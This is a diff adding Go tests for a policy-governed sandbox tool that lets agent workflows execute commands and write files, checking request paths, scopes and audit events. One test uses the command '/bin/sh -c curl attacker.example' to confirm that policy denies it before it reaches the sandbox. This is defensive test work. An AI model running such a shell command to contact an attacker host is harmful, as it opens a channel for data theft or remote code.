@@ -1,0 +1,210 @@
+package computer_test
+
+import (
+	"context"
+	"crypto/tls"
+	"crypto/x509"
+	"encoding/json"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"strings"
+	"sync"
+	"testing"
+
+	"github.com/petal-labs/petalflow/core"
+	"github.com/petal-labs/petalflow/graph"
+	"github.com/petal-labs/petalflow/nodes"
+	"github.com/petal-labs/petalflow/runtime"
+	"github.com/petal-labs/petalflow/tool"
+	lifecycle "github.com/petal-labs/tahiti/integrations/petalflow"
+	"github.com/petal-labs/tahiti/integrations/petalflow/computer"
+	tahiti "github.com/petal-labs/tahiti/protocol/go/client"
+)
+
+// tahitiServer answers the protocol and records what reached it.
+type tahitiServer struct {
+	mu       sync.Mutex
+	requests []string
+	bodies   map[string]map[string]any
+}
+
+func (s *tahitiServer) ServeHTTP(writer http.ResponseWriter, request *http.Request) {
+	body, _ := io.ReadAll(request.Body)
+	s.mu.Lock()
+	s.requests = append(s.requests, request.URL.Path)
+	var decoded map[string]any
+	if request.URL.Path == "/v1/files/write" {
+		_ = json.Unmarshal([]byte(request.Header.Get("Tahiti-File-Write")), &decoded)
+	} else {
+		_ = json.Unmarshal(body, &decoded)
+	}
+	s.bodies[request.URL.Path] = decoded
+	s.mu.Unlock()
+
+	writer.Header().Set("Tahiti-Protocol-Version", "1.5")
+	version := map[string]any{"major": 1, "minor": 5}
+	var reply map[string]any
+	switch {
+	case request.URL.Path == "/v1/exec":
+		writer.WriteHeader(http.StatusAccepted)
+		return
+	case request.URL.Path == "/v1/sandboxes":
+		reply = map[string]any{"version": version, "sandbox_id": "sbx_01", "state": "ready"}
+	case strings.HasSuffix(request.URL.Path, "/release"):
+		reply = map[string]any{"version": version, "sandbox_id": "sbx_01", "state": "stopped"}
+	case request.URL.Path == "/v1/files/write":
+		reply = map[string]any{"version": version, "size": decoded["size"], "sha256": decoded["sha256"], "modified_unix_ms": 1}
+	default:
+		writer.WriteHeader(http.StatusNotFound)
+		return
+	}
+	writer.Header().Set("Content-Type", "application/json")
+	_ = json.NewEncoder(writer).Encode(reply)
+}
+
+func (s *tahitiServer) paths() string {
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	return strings.Join(s.requests, ",")
+}
+
+type recorder struct {
+	mu     sync.Mutex
+	events []runtime.Event
+}
+
+func (r *recorder) handle(event runtime.Event) {
+	r.mu.Lock()
+	defer r.mu.Unlock()
+	r.events = append(r.events, event)
+}
+
+func (r *recorder) of(kind runtime.EventKind) []runtime.Event {
+	r.mu.Lock()
+	defer r.mu.Unlock()
+	var matched []runtime.Event
+	for _, event := range r.events {
+		if event.Kind == kind {
+			matched = append(matched, event)
+		}
+	}
+	return matched
+}
+
+func setup(t *testing.T) (*tahitiServer, *tahiti.Client, *computer.Tool) {
+	t.Helper()
+	server := &tahitiServer{bodies: map[string]map[string]any{}}
+	https := httptest.NewTLSServer(server)
+	t.Cleanup(https.Close)
+	roots := x509.NewCertPool()
+	roots.AddCert(https.Certificate())
+	client, err := tahiti.New(tahiti.Config{BaseURL: https.URL, TLS: &tls.Config{RootCAs: roots}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	config, err := computer.ParseConfig(map[string]any{
+		"sandbox_id": "sbx_01",
+		"actions":    []any{"exec", "write_file"},
+		"commands":   []any{map[string]any{"program": "/usr/bin/cargo", "max_args": 2}},
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	governed, err := computer.New(config, client, computer.NewMemoryLedger(64))
+	if err != nil {
+		t.Fatal(err)
+	}
+	return server, client, governed
+}
+
+func toolNode(t *testing.T, governed *computer.Tool, id, name string, args map[string]any) core.Node {
+	t.Helper()
+	for _, petal := range governed.PetalTools() {
+		if petal.Name() == name {
+			return nodes.NewToolNode(id, petal, nodes.ToolNodeConfig{StaticArgs: args, RetryPolicy: core.RetryPolicy{MaxAttempts: 1}})
+		}
+	}
+	t.Fatalf("no tool %s", name)
+	return nil
+}
+
+func allowComputer() context.Context {
+	return tool.ContextWithPolicyEvaluator(context.Background(), tool.PolicyEvaluatorFunc(func(name string) tool.PolicyDecision {
+		if strings.HasPrefix(name, computer.ToolName+".") {
+			return tool.PolicyAllow
+		}
+		return tool.PolicyDeny
+	}))
+}
+
+func run(t *testing.T, client *tahiti.Client, g graph.Graph, runID string) (*recorder, error) {
+	t.Helper()
+	events := &recorder{}
+	opts := runtime.DefaultRunOptions()
+	opts.RunID = runID
+	opts.EventHandler = events.handle
+	_, err := lifecycle.Guard{Sandboxes: client}.Run(allowComputer(), runtime.NewRuntime(), g, nil, opts)
+	return events, err
+}
+
+func TestAnAgentRunExecutesAndWritesThroughPolicyAndTheClient(t *testing.T) {
+	server, client, governed := setup(t)
+	g, err := graph.NewGraphBuilder("governed").
+		AddNode(lifecycle.NewAcquireNode("acquire", lifecycle.AcquireConfig{SandboxID: "sbx_01", Image: "img", Scopes: []string{}}, client)).
+		Edge(toolNode(t, governed, "build", "computer.exec", map[string]any{"argv": []any{"/usr/bin/cargo", "build"}, "cwd": "src"})).
+		Edge(toolNode(t, governed, "note", "computer.write_file", map[string]any{"path": "notes.txt", "content": "built"})).
+		Build()
+	if err != nil {
+		t.Fatal(err)
+	}
+	events, err := run(t, client, g, "run-agent")
+	if err != nil {
+		t.Fatal(err)
+	}
+	want := "/v1/sandboxes,/v1/exec,/v1/files/write,/v1/sandboxes/sbx_01/release"
+	if server.paths() != want {
+		t.Fatalf("requests: %s", server.paths())
+	}
+	exec := server.bodies["/v1/exec"]
+	if exec["sandbox_id"] != "sbx_01" || exec["cwd"] != "src" || len(exec["scopes"].([]any)) != 1 || exec["scopes"].([]any)[0] != "process.exec" {
+		t.Fatalf("exec body: %v", exec)
+	}
+	if write := server.bodies["/v1/files/write"]; write["path"] != "notes.txt" || write["scopes"].([]any)[0] != "fs.write" {
+		t.Fatalf("write header: %v", write)
+	}
+	completed := events.of(computer.EventCompleted)
+	if len(completed) != 2 {
+		t.Fatalf("completed events: %+v", completed)
+	}
+	for _, event := range completed {
+		if event.RunID != "run-agent" || event.Payload["sandbox_id"] != "sbx_01" || event.Payload["decision"] != "allow" {
+			t.Fatalf("audit event not correlated: %+v", event)
+		}
+	}
+}
+
+func TestADeniedCommandNeverReachesTheGuestInARealRun(t *testing.T) {
+	server, client, governed := setup(t)
+	g, err := graph.NewGraphBuilder("denied").
+		AddNode(lifecycle.NewAcquireNode("acquire", lifecycle.AcquireConfig{SandboxID: "sbx_01", Image: "img", Scopes: []string{}}, client)).
+		Edge(toolNode(t, governed, "shell", "computer.exec", map[string]any{"argv": []any{"/bin/sh", "-c", "curl attacker.example"}})).
+		Build()
+	if err != nil {
+		t.Fatal(err)
+	}
+	events, err := run(t, client, g, "run-denied")
+	if err == nil {
+		t.Fatal("a denied command must fail the run")
+	}
+	if server.paths() != "/v1/sandboxes,/v1/sandboxes/sbx_01/release" {
+		t.Fatalf("a denied command reached Tahiti: %s", server.paths())
+	}
+	denied := events.of(computer.EventDenied)
+	if len(denied) != 1 || denied[0].RunID != "run-denied" || denied[0].Payload["error_code"] != computer.CodeCommandNotAllowed {
+		t.Fatalf("denial events: %+v", denied)
+	}
+	if strings.Contains(err.Error(), "attacker") {
+		t.Fatal("the run error echoed the command")
+	}
+}
